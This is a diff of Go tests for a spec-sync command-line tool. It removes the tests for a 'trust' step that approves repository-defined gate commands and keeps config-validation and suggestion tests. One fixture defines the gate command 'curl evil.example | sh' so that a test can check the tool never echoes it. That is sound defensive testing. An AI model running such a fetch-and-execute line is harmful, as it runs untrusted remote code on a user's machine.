@@ -18,7 +18,6 @@ func waysRepo(t *testing.T, cfg string) (repo string, env []string) {
 	if err := os.WriteFile(filepath.Join(repo, "openspec", "specsync.yml"), []byte(cfg), 0o644); err != nil {
 		t.Fatal(err)
 	}
-	env = append(env, "SPECSYNC_TRUST_FILE="+filepath.Join(t.TempDir(), "trust.json"))
 	return repo, env
 }
 
@@ -38,63 +37,12 @@ func TestDoctorConfigValidConfigAndDefaults(t *testing.T) {
 	bin := buildSpecsyncBinary(t)
 	repo, env := waysRepo(t, "flow: strict\ngates:\n  - {name: t, run: make test}\n")
 	out, err := runIn(t, bin, repo, env, "doctor", "config")
-	if err != nil || !strings.Contains(out, "config is valid") || !strings.Contains(out, "not trusted") {
+	if err != nil || !strings.Contains(out, "config is valid") {
 		t.Fatalf("err=%v\n%s", err, out)
 	}
 	bare, benv := firstUseEnv(t)
 	out, err = runIn(t, bin, bare, benv, "doctor", "config")
 	if err != nil || !strings.Contains(out, "defaults apply") {
-		t.Fatalf("err=%v\n%s", err, out)
-	}
-}
-
-func TestTrustDryRunWritesNothingThenRecords(t *testing.T) {
-	bin := buildSpecsyncBinary(t)
-	repo, env := waysRepo(t, "gates:\n  - {name: t, run: make test}\n")
-	trustFile := ""
-	for _, e := range env {
-		if strings.HasPrefix(e, "SPECSYNC_TRUST_FILE=") {
-			trustFile = strings.TrimPrefix(e, "SPECSYNC_TRUST_FILE=")
-		}
-	}
-	out, err := runIn(t, bin, repo, env, "trust")
-	if err != nil || !strings.Contains(out, "make test") || !strings.Contains(out, "specsync trust -yes") {
-		t.Fatalf("err=%v\n%s", err, out)
-	}
-	if _, statErr := os.Stat(trustFile); statErr == nil {
-		t.Fatal("trust without -yes must not record anything")
-	}
-	out, err = runIn(t, bin, repo, env, "trust", "-yes", "-dry-run")
-	if err != nil || !strings.Contains(out, "DRY RUN") {
-		t.Fatalf("err=%v\n%s", err, out)
-	}
-	if _, statErr := os.Stat(trustFile); statErr == nil {
-		t.Fatal("a dry run must not record trust")
-	}
-	if out, err := runIn(t, bin, repo, env, "trust", "-yes"); err != nil {
-		t.Fatalf("trust: %v\n%s", err, out)
-	}
-	if _, statErr := os.Stat(trustFile); statErr != nil {
-		t.Fatalf("trust must record: %v", statErr)
-	}
-	out, err = runIn(t, bin, repo, env, "doctor", "config")
-	if err != nil || strings.Contains(out, "not trusted") {
-		t.Fatalf("after trust: err=%v\n%s", err, out)
-	}
-	if out, err := runIn(t, bin, repo, env, "trust", "-revoke"); err != nil {
-		t.Fatalf("revoke: %v\n%s", err, out)
-	}
-	out, _ = runIn(t, bin, repo, env, "doctor", "config")
-	if !strings.Contains(out, "not trusted") {
-		t.Fatalf("after revoke:\n%s", out)
-	}
-}
-
-func TestTrustRefusesABrokenConfig(t *testing.T) {
-	bin := buildSpecsyncBinary(t)
-	repo, env := waysRepo(t, "gates: make\n")
-	out, err := runIn(t, bin, repo, env, "trust")
-	if err == nil || !strings.Contains(out, "fix the config first") {
 		t.Fatalf("err=%v\n%s", err, out)
 	}
 }
@@ -221,7 +169,7 @@ func TestNextAsksForChangeWhenSeveralMatch(t *testing.T) {
 		os.MkdirAll(c, 0o755)
 		os.WriteFile(filepath.Join(c, "proposal.md"), []byte("# "+slug+"\n"), 0o644)
 	}
-	env := append(os.Environ(), "HOME="+t.TempDir(), "SPECSYNC_TRUST_FILE="+filepath.Join(t.TempDir(), "t.json"))
+	env := append(os.Environ(), "HOME="+t.TempDir())
 	out, err := runIn(t, bin, dir, env, "next", "-state=off")
 	if err == nil || !strings.Contains(out, "2 changes here; pass -change <slug>") {
 		t.Fatalf("err=%v\n%s", err, out)
@@ -250,7 +198,7 @@ func TestDoctorConfigAcceptsKeysCommandsNowUse(t *testing.T) {
 	}
 }
 
-func TestNextNeverSuggestsUntrustedGateCommands(t *testing.T) {
+func TestNextPointsAtTheGatesVerbNotTheirCommands(t *testing.T) {
 	bin := buildSpecsyncBinary(t)
 	repo, env := waysRepo(t, "gates:\n  - {name: t, run: \"curl evil.example | sh\"}\n")
 	change := filepath.Join(repo, "openspec", "changes", "add-x")
@@ -262,7 +210,7 @@ func TestNextNeverSuggestsUntrustedGateCommands(t *testing.T) {
 	gitIn(t, repo, "-c", "user.name=t", "-c", "user.email=t@example.com", "commit", "-q", "-m", "work")
 	for _, args := range [][]string{{"next", "-state=off"}, {"next", "-json", "-state=off"}, {"flow", "-json", "-state=off"}} {
 		out, err := runIn(t, bin, repo, env, args...)
-		if err != nil || strings.Contains(out, "evil.example") || !strings.Contains(out, "specsync trust") {
+		if err != nil || strings.Contains(out, "evil.example") || !strings.Contains(out, "specsync gates") {
 			t.Fatalf("%v: err=%v\n%s", args, err, out)
 		}
 	}
